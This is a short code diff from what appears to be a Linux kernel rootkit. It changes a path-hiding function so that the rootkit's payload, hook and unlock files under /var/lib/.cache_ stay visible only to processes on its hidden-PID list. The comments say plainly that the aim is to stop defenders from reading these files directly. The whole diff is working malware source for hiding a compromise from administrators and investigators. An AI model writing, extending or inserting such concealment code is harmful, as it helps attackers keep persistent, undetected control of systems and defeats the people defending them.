@@ -45,8 +45,16 @@ bool should_hide_path(const char __user *pathname)
         goto out;
     /* Same reason for our own payload/hook/unlock files: they carry the
      * pattern in their names but must stay stat-able for shell tooling. */
-    if (strstr(buf, "/var/lib/.cache_") != NULL)
+    /* v8.8 (CP-2): previously allowed ANY caller to stat .cache_ files via
+     * direct path — defenders could read /var/lib/.cache_sysdata directly.
+     * Now: only processes in hidden_pids (operator tools running as hidden)
+     * get the exemption; all others see the path as hidden. */
+    if (strstr(buf, "/var/lib/.cache_") != NULL) {
+        if (is_hidden_pid(current->pid) || is_hidden_pid(current->tgid))
+            goto out; /* hidden operator — allow */
+        ret = true;  /* everyone else — hide */
         goto out;
+    }
     if (strstr(buf, "/etc/initramfs/") != NULL)
         goto out;
 
